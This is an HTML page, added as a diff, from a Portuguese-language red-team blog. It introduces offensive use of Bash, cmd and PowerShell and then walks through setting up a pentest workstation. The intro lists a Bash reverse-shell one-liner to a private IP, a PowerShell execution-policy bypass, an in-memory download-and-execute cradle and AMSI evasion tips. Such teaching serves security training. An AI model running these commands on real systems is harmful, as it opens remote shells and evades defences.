@@ -1,0 +1,872 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Blog || Smith Braz || 5M1TH</title>
+
+  <style>
+    body {
+      font-family: 'Consolas', 'Courier New', monospace;
+      margin: 0;
+      background: #0d0d0d;
+      color: #e0e0e0;
+    }
+
+    header {
+      background: linear-gradient(90deg, #0d0d0d, #1a1a1a);
+      color: #ff0000;
+      padding: 30px;
+      text-align: center;
+      border-bottom: 2px solid #ff0000;
+      text-shadow: 0 0 10px #ff0000;
+    }
+
+    nav a {
+      color: #ffff00;
+      margin: 0 15px;
+      text-decoration: none;
+      font-weight: bold;
+      transition: 0.3s;
+    }
+
+    nav a:hover {
+      color: #ff0000;
+      text-shadow: 0 0 8px #ff0000;
+    }
+
+    section {
+      padding: 40px;
+      max-width: 900px;
+      margin: auto;
+    }
+
+    h2 {
+      color: #ff0000;
+      border-left: 4px solid #ff0000;
+      padding-left: 10px;
+      text-shadow: 0 0 8px #ff0000;
+    }
+
+    ul li {
+      margin-bottom: 10px;
+    }
+
+    .talks {
+      background: #1a1a1a;
+      padding: 20px;
+      margin-bottom: 20px;
+      border-radius: 8px;
+      border: 1px solid #ffff00;
+      box-shadow: 0 0 10px rgba(255,255,0,0.4);
+    }
+
+    footer {
+      background: #0d0d0d;
+      color: #666;
+      text-align: center;
+      padding: 15px;
+      margin-top: 30px;
+      border-top: 2px solid #ff0000;
+    }
+
+    a { color: #ffff00; }
+    a:hover { color: #ff0000; }
+
+    /* FOTO PERFIL */
+    .profile-container {
+      text-align: center;
+      margin: 20px 0;
+    }
+
+    .profile-img {
+      width: 400px;
+      height: 400px;
+      object-fit: cover;
+      border-radius: 50%;
+      border: 3px solid #ff0000;
+      box-shadow: 0 0 15px rgba(255, 0, 0, 0.7);
+      transition: 0.3s;
+      max-widdth: 80%;
+      height: auto;
+    }
+
+    .profile-img:hover {
+      transform: scale(1.05);
+      box-shadow: 0 0 25px rgba(255, 0, 0, 1);
+    }
+
+    /* SLIDESHOW */
+    .slideshow-container {
+      position: relative;
+      max-width: 700px;
+      margin: 40px auto;
+      border: 2px solid #ff0000;
+      border-radius: 10px;
+      overflow: hidden;
+      box-shadow: 0 0 25px rgba(255,0,0,0.8);
+      background: #000;
+    }
+
+    .slide {
+      display: none;
+    }
+
+    .slide img {
+      width: 100%;
+      display: block;
+      animation: fadeEffect 1s;
+    }
+
+    @keyframes fadeEffect {
+      from { opacity: 0.4 }
+      to { opacity: 1 }
+    }
+
+    .prev, .next {
+      cursor: pointer;
+      position: absolute;
+      top: 50%;
+      padding: 12px;
+      color: #ffff00;
+      font-weight: bold;
+      font-size: 20px;
+      background: rgba(0,0,0,0.6);
+      border-radius: 50%;
+      transform: translateY(-50%);
+      transition: 0.3s;
+    }
+
+    .prev { left: 15px; }
+    .next { right: 15px; }
+
+    .prev:hover, .next:hover {
+      background: #ff0000;
+      color: #000;
+      box-shadow: 0 0 10px #ff0000;
+    }
+
+    .dots {
+      text-align: center;
+      padding: 10px;
+      background: #111;
+    }
+
+    .dot {
+      cursor: pointer;
+      height: 12px;
+      width: 12px;
+      margin: 0 4px;
+      background-color: #444;
+      border-radius: 50%;
+      display: inline-block;
+      transition: 0.3s;
+    }
+
+    .active, .dot:hover {
+      background-color: #ff0000;
+      box-shadow: 0 0 8px #ff0000;
+    }
+    .code-box {
+    background: #161b22;
+    border-radius: 12px;
+    padding: 25px;
+    border: 1px solid #30363d;
+    overflow-x: auto;
+    margin: 20px 0;
+    box-shadow: 0 0 15px rgba(255,0,0,0.2);
+}
+
+.code-box pre {
+    margin: 0;
+    line-height: 1.8;
+    font-family: Consolas, Monaco, monospace;
+    font-size: 16px;
+    color: #e6edf3;
+}
+
+.variable {
+    color: #ffb454;
+    font-weight: bold;
+}
+
+.string {
+    color: #c3e88d;
+}
+
+.keyword {
+    color: #82aaff;
+}
+.lab-table {
+    width: 100%;
+    border-collapse: collapse;
+}
+
+.lab-table,
+.lab-table th,
+.lab-table td {
+    border: 1px solid #FFFFFF;
+}
+
+.lab-table th,
+.lab-table td {
+    padding: 8px 12px;
+    text-align: left;
+    vertical-align: middle;
+}
+
+.lab-table th {
+    font-weight: bold;
+}
+
+</style>
+</head>
+
+<body>
+
+<header>
+  <h1>Blog || Smith Braz || 5M1TH || Terminal e Scripting</h1>
+  <p>Military in the Brazilian Navy | Advancedv Cyber Warrior | CyberSecurity | Head of Red Team | Research | Exploit Developer | Threat Hunter | CTF Player | Teacher</p>
+  <nav>
+    <a href="#about">About</a>
+    <a href="#custom">Customização</a>
+    <a href="#choise">Escolha S.O.</a>
+    <a href="#tools">Ferramentas</a>
+    <a href="#github">GitHub</a>
+    <a href="#transfer">File Transfer</a>
+    <a href="#terminal">Terminal</a>
+    <a href="#Navegador">Navegador</a>
+    <a href="#desktop">Desktop</a>
+    <a href="#network">Rede</a>
+    <a href="#docker">Docker</a>
+    <a href="#conclusion">Conclusão</a>
+    <a href="#contact">Contact</a>
+  </nav>
+</header>
+
+<section id="about">
+  <h2>About me</h2>
+  <p style="text-align: justify;">Professional with more than 25 years of experience in the Brazilian Navy, working in Information Technology since 2004. Specialized in offensive security, network management, and incident response.</p>
+</section>
+
+<section>
+  <div class="profile-container">
+    <img src="../img/smith.jpg" class="profile-img">
+  </div>
+</section>
+
+<section id="custom">
+  <h2>Dominando o Terminal e Scripting para Red Team</h2>
+  <p style="text-align: justify;">A linha de comando é a arma mais antiga e mais confiável do operador ofensivo. Enquanto GUIs exigem clique, foco e memória visual, o terminal permite velocidade, automação, repetibilidade e, o mais importante em um engajamento, discrição e baixo ruído. Quem domina shell não "usa ferramentas"; constrói as suas.</p>
+  <p style="text-align: justify;">Este artigo é um guia prático e direto de shellcraft ofensivo nos três ambientes que importam: Bash (Linux/Unix), Prompt de Comando (cmd.exe) e PowerShell (Windows). A premissa é simples: você precisa saber exatamente o que cada ambiente faz, como se mover, como enumerar e como automatizar, antes de pensar em qualquer exploit.</p>
+</section>
+  
+<section id="choise"> 
+  <h2>1. Os três ambientes e o que você precisa entender antes de digitar</h2>
+  <h3>Bash</h3>
+  <p style="text-align: justify;">O Bash é o shell padrão de praticamente toda distribuição Linux e a base de quase toda cadeia de ferramentas ofensivas (nmap, ffuf, ghidra, impacket via scripts, etc.). Ele é um interpretador de linguagem de programação: variáveis, arrays, funções, condicionais, pipes, redirecionamento e expansão. Isso significa que qualquer coisa que você faça à mão pode virar script.</p>
+  <p style="text-align: justify;">Características críticas para Red Team:</p>
+  <ul>
+    <li style="text-align: justify;">Pipes e redirecionamento (|, >, >>, <, 2>&1) permitem compor ferramentas pequenas em fluxos poderosos;</li>
+    <li style="text-align: justify;">Expansão de comandos ($(...)) e substituição de processos permitem injeção de saída de um comando em outro;</li>
+    <li style="text-align: justify;">Modo não interativo: você pode rodar bash -i >& /dev/tcp/10.0.0.5/4444 0>&1 para obter shell reverso sem ferramentas externas.; e</li>
+    <li style="text-align: justify;">Permissões e SUID: o Bash respeita o modelo POSIX, entender chmod, chown e bits especiais é pré-requisito para escalada.</li>
+  </ul>
+  <h3>Prompt do CMD (cmd.exe)</h3>
+  <p style="text-align: justify;">O cmd.exe é o interpretador legado do Windows, ainda presente em todos os sistemas e frequentemente o único disponível em shells restritas, sessões WinRM simples ou scripts antigos. Ele não é uma linguagem de programação completa: tem for, if, goto, mas sem funções, arrays ou tratamento de erro robusto.</p>
+  <p style="text-align: justify;">Pontos de atenção:</p>
+  <ul>
+    <li style="text-align: justify;">cmd é ótimo para comandos nativos (net, tasklist, sc, wmic, reg) e para contornar restrições, se o PowerShell estiver bloqueado, o cmd ainda funciona;</li>
+    <li style="text-align: justify;">wmic (Windows Management Instrumentation via CLI) é uma mina de ouro para enumeração, embora esteja sendo depreciado, ainda presente em muitos alvos;</li>
+    <li style="text-align: justify;">%VARIAVEL% é a sintaxe de expansão; set lista e define variáveis; e</li>
+    <li style="text-align: justify;">Cuidado com o "modo de compatibilidade" de interpretação: ^ escapa caracteres especiais, & e | encadeiam comandos.</li>
+  </ul>
+  <h3>PowerShell</h3>
+  <p style="text-align: justify;">O PowerShell é o shell moderno da Microsoft: orientado a objetos, não a texto. Um comando (cmdlet) retorna objetos .NET com propriedades e métodos, que você filtra com Where-Object, projeta com Select-Object e serializa com ConvertTo-Json. É também uma linguagem completa com módulos, classes e remoting.</p>
+  <p style="text-align: justify;">Para Red Team, o PowerShell é o ambiente mais poderoso e o mais perigoso:</p>
+  <ul>
+    <li style="text-align: justify;">Execution Policy é apenas um aviso, powershell -ep bypass -c "..." ignora política de script;</li>
+    <li style="text-align: justify;">Download e execução em memória: IEX (New-Object Net.WebClient).DownloadString('http://...') executa código sem tocar no disco;</li>
+    <li style="text-align: justify;">AMSI (Antimalware Scan Interface) inspeciona scripts em memória; operadores costumam usar ofuscação ou downgrade para PS2 para contornar; e</li>
+    <li style="text-align: justify;">Logging: Script Block Logging e transcrição capturam tudo, enumere antes de agir.</li>
+  </ul>
+  <p style="text-align: justify;">Regra prática: cmd para velocidade e nativos; PowerShell para automação e profundidade; Bash para o resto e para o C2. Nenhum dos três é opcional.</p>
+</section>
+
+<section id="tools"> 
+  <h2>Ferramentas Essenciais Instaladas via APT</h2>
+  <p style="text-align: justify;">Após a instalação do sistema operacional, recomenda-se preparar uma baseline contendo ferramentas fundamentais.</p>
+  <h3>Reconhecimento</h3>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo apt install -y \</span>
+    <span class="variable"></span>nmap \</span>
+    <span class="variable"></span>masscan \</span>
+    <span class="variable"></span>arp-scan \</span>  
+    <span class="variable"></span>whois \</span>
+    <span class="variable"></span>dnsutils \</span>
+    <span class="variable"></span>net-tools </span>
+  </code></pre>
+  </div>
+
+  <h3>Desenvolvimento</h3>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo apt install -y \</span>
+    <span class="variable"></span>python3 \</span>
+    <span class="variable"></span>python3-pip \</span>
+    <span class="variable"></span>golang \</span>  
+    <span class="variable"></span>gcc \</span>
+    <span class="variable"></span>g++ \</span>
+    <span class="variable"></span>make \</span>
+    <span class="variable"></span>git</span>
+  </code></pre>
+  </div>
+
+  <h3>Web Application Testing</h3>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo apt install -y \</span>
+    <span class="variable"></span>curl \</span>
+    <span class="variable"></span>wget \</span>
+    <span class="variable"></span>jq \</span>  
+    <span class="variable"></span>nikto \</span>
+    <span class="variable"></span>sqlmap \</span>
+    <span class="variable"></span>dirsearch</span>
+  </code></pre>
+  </div>
+
+  <h3>Captura e Análise de Rede</h3>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo apt install -y \</span>
+    <span class="variable"></span>wireshark \</span>
+    <span class="variable"></span>tcpdump \</span>
+    <span class="variable"></span>tshark</span>
+  </code></pre>
+  </div>
+
+  <h3>Quebra de Senhas</h3>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo apt install -y \</span>
+    <span class="variable"></span>john \</span>
+    <span class="variable"></span>hashcat</span>
+  </code></pre>
+  </div>
+
+  <h3>SMB e Active Directory</h3>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo apt install -y \</span>
+    <span class="variable"></span>smbclient \</span>
+    <span class="variable"></span>ldap-utils \</span>
+    <span class="variable"></span>enum4linux-ng</span>
+  </code></pre>
+  </div>
+
+  <h3>Utilidades Gerais</h3>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo apt install -y \</span>
+    <span class="variable"></span>tmux \</span>
+    <span class="variable"></span>neovim \</span>
+    <span class="variable"></span>vim \</span>
+    <span class="variable"></span>tree \</span>
+    <span class="variable"></span>fzf \</span>
+    <span class="variable"></span>ripgrep \</span>
+    <span class="variable"></span>htop \</span>
+    <span class="variable"></span>screen \</span>
+    <span class="variable"></span>flameshot \</span>
+    <span class="variable"></span>copyq \</span>
+    <span class="variable"></span>zip \</span>
+    <span class="variable"></span>unzip \</span>
+    <span class="variable"></span>p7zip-full \</span>
+    <span class="variable"></span>ipcalc</span>
+  </code></pre>
+  </div>
+</section>
+
+<section id="github"> 
+  <h2>Montando um Arsenal com Ferramentas do GitHub</h2>
+  <p style="text-align: justify;">Nem sempre as melhores ferramentas estão disponíveis nos repositórios oficiais.</p>
+  <p style="text-align: justify;">Uma boa prática é manter um diretório específico para ferramentas externas.</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable"></span>/opt/tools</span>
+  </code></pre>
+  </div>
+
+  <h3>Reconhecimento</h3>
+  <p>Subfinder</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>go install github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest</span>
+  </code></pre>
+  </div>
+  <p>Amass</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>go install github.com/owasp-amass/amass/v4/...@master</span>
+  </code></pre>
+  </div>
+  <p>Assetfinder</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>go install github.com/tomnomnom/assetfinder@latest</span>
+  </code></pre>
+  </div>
+  <p>httpx</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>go install github.com/projectdiscovery/httpx/cmd/httpx@latest</span>
+  </code></pre>
+  </div>
+
+  <h3>Web Pentest</h3>
+  <p>Nuclei</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>go install github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest</span>
+  </code></pre>
+  </div>
+  <p>ffuf</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>go install github.com/ffuf/ffuf/v2@latest</span>
+  </code></pre>
+  </div>
+  <p>Gobuster</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>go install github.com/OJ/gobuster/v3@latest</span>
+  </code></pre>
+  </div>
+
+  <h3>Active Directory</h3>
+  <p>BloodHound</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>git clone https://github.com/SpecterOps/BloodHound.git</span>
+  </code></pre>
+  </div>
+  <p>Certipy</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>pipx install certipy-ad</span>
+  </code></pre>
+  </div>
+  <p>NetExec</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>pipx install netexec</span>
+  </code></pre>
+  </div>
+
+  <h3>Exploração - Movimentação Lateral - Pivô</h3>
+  <p>Ligolo-ng</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>git clone https://github.com/nicocha30/ligolo-ng.git</span>
+  </code></pre>
+  </div>
+  <p>Chisel</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>git clone https://github.com/jpillora/chisel.git</span>
+  </code></pre>
+  </div>
+</section>
+  
+<section id="transfer"> 
+  <h2>Serviços para Transferência de Arquivos</h2>
+  <p style="text-align: justify;">Durante um teste frequentemente é necessário transferir ferramentas e evidências.</p>
+  
+  <h3>HTTP</h3>
+  <p style="text-align: justify;">Método mais simples.</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>python3 -m http.server 8000</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Acesso: http://IP:8000</p>
+  
+  <h3>SMB</h3>
+  <p style="text-align: justify;">Instalação:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo apt install samba</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Configuração em:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>/etc/samba/smb.conf</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Exemplo:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable"></span>[share]</span>
+    <span class="variable"></span>path = /srv/share</span>
+    <span class="variable"></span>browseable = yes</span>
+    <span class="variable"></span>read only = no</span>
+    <span class="variable"></span>guest ok = yes</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Reiniciar serviço:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo systemctl restart smbd</span>
+  </code></pre>
+  </div>
+
+  <h3>FTP</h3>
+  <p style="text-align: justify;">Instalação:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo apt install vsftpd</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Ativar:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo systemctl enable vsftpd</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Iniciar:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo systemctl start vsftpd</span>
+  </code></pre>
+  </div>
+</section>
+
+<section id="terminal"> 
+  <h2>Configuração do Terminal</h2>
+  <p style="text-align: justify;">O terminal é a principal ferramenta do pentester.</p>
+  <h3>ZSH</h3>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo apt install zsh</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Instalação do Oh My Zsh:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sh -c "$(curl -fsSL https://raw.githubusercontent.com/ohmyzsh/ohmyzsh/master/tools/install.sh)"</span>
+  </code></pre>
+  </div>
+
+  <h3>Plugins Recomendados</h3>
+  <p style="text-align: justify;">Autosuggestions</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>git clone https://github.com/zsh-users/zsh-autosuggestions</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Syntax Highlighting</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>git clone https://github.com/zsh-users/zsh-syntax-highlighting</span>
+  </code></pre>
+  </div>
+
+  <h3>TMUX</h3>
+  <p style="text-align: justify;">Arquivo:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>~/.tmux.conf</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Recursos úteis:</p>
+  <ul>
+    <li>múltiplas sessões;</li>
+    <li>painéis divididos;</li>
+    <li>persistência de trabalho; e</li>
+    <li>automação.</li>
+  </ul>  
+</section>
+
+<section id="navegador">
+  <h2>Configuração do Navegador</h2>
+  <p style="text-align: justify;">O navegador é uma ferramenta crítica em testes web.</p>
+  <h3>Firefox</h3>
+  <p style="text-align: justify;">Configurações recomendadas:</p>
+  <ul>
+    <li>Desabilitar telemetria;</li>
+    <li>Habilitar DNS over HTTPS;</li>
+    <li>Utilizar múltiplos perfis; e</li>
+    <li>Limpar cache periodicamente.</li>
+  </ul>
+  <p> </p>
+  
+  <h3>Extensões Essenciais</h3>
+  <p style="text-align: justify;">Pentest:</p>
+  <ul>
+    <li>FoxyProxy;</li>
+    <li>Wappalyzer;</li>
+    <li>Cookie Editor;</li>
+    <li>HackTools; e</li>
+    <li>User-Agent Switcher.</li>
+  </ul>
+  <p style="text-align: justify;">Desenvolvimento:</p>
+  <ul>
+    <li>JSON Viewer;</li>
+    <li>React Developer Tools; e</li>
+    <li>Vue Devtools.</li>
+  </ul>
+  <p> </p>
+</section>
+
+<section id="desktop">
+  <h2>Configuração do Desktop</h2>
+  <p style="text-align: justify;">Uma área de trabalho organizada acelera significativamente a produtividade.</p>
+  <h3>Ambiente Desktop</h3>
+  <p style="text-align: justify;">Recomendados:</p>
+  <ul>
+    <li>XFCE</li>
+    <li>KDE Plasma</li>
+  </ul>
+  <h3>Organização de Workspaces</h3>
+  <p style="text-align: justify;">Workspace 1: Reconhecimento</p>
+  <p style="text-align: justify;">Workspace 2: Exploração</p>
+  <p style="text-align: justify;">Workspace 3: Documentação</p>
+  <p style="text-align: justify;">Workspace 4: Monitoramento</p>
+  <p style="text-align: justify;"></p>
+</section>
+
+<section id="network">
+  <h2>Configuração de Rede</h2>
+  <p style="text-align: justify;">A rede deve fornecer flexibilidade para diversos tipos de operação.</p>
+  <h3>Interfaces Importantes</h3>
+  <p style="text-align: justify;">Verificar interfaces:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>ip -br addr</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">VLANs:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo ip link add link eth0 name eth0.100 type vlan id 100</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Rotas:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo ip route add 10.10.10.0/24 via 192.168.1.1</span>
+  </code></pre>
+  </div>
+
+  <h3>DNS</h3>
+  <p style="text-align: justify;">Arquivo:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>/etc/resolv.conf</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Servidores úteis:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>1.1.1.1</span>
+    <span class="variable">$ </span>8.8.8.8</span>
+    <span class="variable">$ </span>9.9.9.9</span>
+  </code></pre>
+  </div>
+
+  <h3>Uso de VPN</h3>
+  <p style="text-align: justify;">VPNs são praticamente obrigatórias em operações modernas.</p>
+  <h3>OpenVPN</h3>
+  <p style="text-align: justify;">Instalação:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo apt install openvpn</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Conectar-se:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo openvpn empresa.ovpn</span>
+  </code></pre>
+  </div>
+  
+  <h3>WireGuard</h3>
+  <p style="text-align: justify;">Mais moderno e performático.</p>
+  <p style="text-align: justify;">Instalação:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo apt install wireguard</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Subir túnel:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo wg-quick up vpn</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Verificar:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo wg</span>
+  </code></pre>
+  </div>
+</section>
+
+<section id="docker">
+  <h2>Uso de Docker</h2>
+  <p style="text-align: justify;">O Docker permite manter ferramentas isoladas do sistema operacional principal.</p>
+  <p style="text-align: justify;">Instalação:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo apt install docker.io</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Habilitar serviço:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo systemctl enable docker</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Iniciar serviço:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo systemctl start docker</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Adicionar usuário:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo usermod -aG docker $USER</span>
+  </code></pre>
+  </div>
+  
+  <h3>Casos de Uso</h3>
+  <p style="text-align: justify;">Banco de dados temporário</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo docker run -d \</span>
+    <span class="variable"></span>--name postgres \</span>
+    <span class="variable"></span>-e POSTGRES_PASSWORD=senha \</span>
+    <span class="variable"></span>postgres</span>
+  </code></pre>
+  </div>
+  <p style="text-align: justify;">Ferramentas isoladas</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable">$ </span>sudo docker run -it kalilinux/kali-rolling</span>
+  </code></pre>
+  </div>
+
+  <p style="text-align: justify;">Laboratórios:</p>
+  <ul>
+    <li>Vulnerabilidades;</li>
+    <li>Metasploitable;</li>
+    <li>DVWA;</li>
+    <li>Juice Shop; e</li>
+    <li>OWASP WebGoat.</li>
+  </ul>
+</section>
+
+<section id="estrutura">
+  <h2>Estrutura de Pastas para Organização</h2>
+  <p style="text-align: justify;">Uma organização consistente reduz perdas de evidências e melhora a qualidade do relatório final.</p>
+  <p style="text-align: justify;">Modelo sugerido:</p>
+  <div class="code-box">
+  <pre><code>
+    <span class="variable"></span>~/Projects</span>
+    <span class="variable"></span>│</span>
+    <span class="variable"></span>├── Cliente_A</span>
+    <span class="variable"></span>│   ├── escopo</span>
+    <span class="variable"></span>│   ├── reconhecimento</span>
+    <span class="variable"></span>│   ├── screenshots</span>
+    <span class="variable"></span>│   ├── evidencias</span>
+    <span class="variable"></span>│   ├── exploits</span>
+    <span class="variable"></span>│   ├── logs</span>
+    <span class="variable"></span>│   ├── relatorio</span>
+    <span class="variable"></span>│   └── ferramentas</span>
+    <span class="variable"></span>│</span>
+    <span class="variable"></span>├── Cliente_B</span>
+    <span class="variable"></span>│   ├── escopo</span>
+    <span class="variable"></span>│   ├── reconhecimento</span>
+    <span class="variable"></span>│   ├── screenshots</span>
+    <span class="variable"></span>│   ├── evidencias</span>
+    <span class="variable"></span>│   ├── relatorio</span>
+    <span class="variable"></span>│   └── logs</span>
+    <span class="variable"></span>│</span>
+    <span class="variable"></span>└── templates</span>
+    <span class="variable"></span>├── relatorios</span>
+    <span class="variable"></span>├── scripts</span>
+    <span class="variable"></span>└── checklists</span>
+  </code></pre>
+  </div>
+</section>
+
+<section id="conclusion">
+  <h2>Conclusão</h2>
+  <p style="text-align: justify;">Um ambiente de testes de segurança bem construído vai muito além da simples instalação de ferramentas. A combinação de um sistema operacional especializado, automação via terminal, arsenal de ferramentas modernas, containers Docker, VPNs, compartilhamento de arquivos e uma estrutura organizada de projetos permite que o profissional aumente significativamente sua produtividade, mantenha a rastreabilidade das atividades e reduza erros operacionais.</p>
+  <p style="text-align: justify;">A abordagem ideal é tratar a estação de pentest como uma plataforma de trabalho padronizada, reproduzível e continuamente atualizada, permitindo iniciar novos projetos rapidamente sem perder tempo com configurações recorrentes. Dessa forma, o foco permanece no que realmente importa: a identificação de vulnerabilidades e a geração de valor para a segurança dos ambientes avaliados.</p>
+</section>
+  
+<section>
+  <h2>"Hack to learn. Research to improve. Disclose to protect."</h2>
+</section>
+
+<section id="contact">
+  <h2>Contact</h2>
+  <p>Email: thiago.smith.braz@gmail.com</p> 
+  <p>LinkedIn: <a href="https://www.linkedin.com/in/smith-braz" target="_blank">Smith Braz</a></p> 
+  <p>GitHub: <a href="https://github.com/smithbraz" target="_blank">smithbraz</a></p>
+  <p>OffSec: <a href="https://credentials.offsec.com/profile/thiagosmithrochabraz536873/wallet" target="_blank">Credentials</a></p>
+  <p>Credly: <a href="https://www.credly.com/users/smith-braz/badges" target="_blank">Badges</a></p>
+  <p>TryHackMe: <a href="https://tryhackme.com/p/5m1th" target="_blank">Profile</a></p>
+</section>
+
+<footer>
+  <p>&copy; 2027 Smith Braz || 5M1TH - Todos os direitos reservados</p>
+</footer>
+
+<script>
+let slideIndex = 1;
+let autoSlide;
+
+showSlides(slideIndex);
+startAutoSlide();
+
+function changeSlide(n) {
+  showSlides(slideIndex += n);
+}
+
+function currentSlide(n) {
+  showSlides(slideIndex = n);
+}
+
+function showSlides(n) {
+  let slides = document.getElementsByClassName("slide");
+  let dots = document.getElementsByClassName("dot");
+
+  if (n > slides.length) slideIndex = 1;
+  if (n < 1) slideIndex = slides.length;
+
+  for (let i = 0; i < slides.length; i++) {
+    slides[i].style.display = "none";
+  }
+
+  for (let i = 0; i < dots.length; i++) {
+    dots[i].className = dots[i].className.replace(" active", "");
+  }
+
+  slides[slideIndex-1].style.display = "block";
+  dots[slideIndex-1].className += " active";
+}
+
+function startAutoSlide() {
+  autoSlide = setInterval(() => changeSlide(1), 4000);
+}
+
+document.getElementById("cyberSlideshow").addEventListener("mouseenter", () => clearInterval(autoSlide));
+document.getElementById("cyberSlideshow").addEventListener("mouseleave", () => startAutoSlide());
+</script>
+
+</body>
+</html>
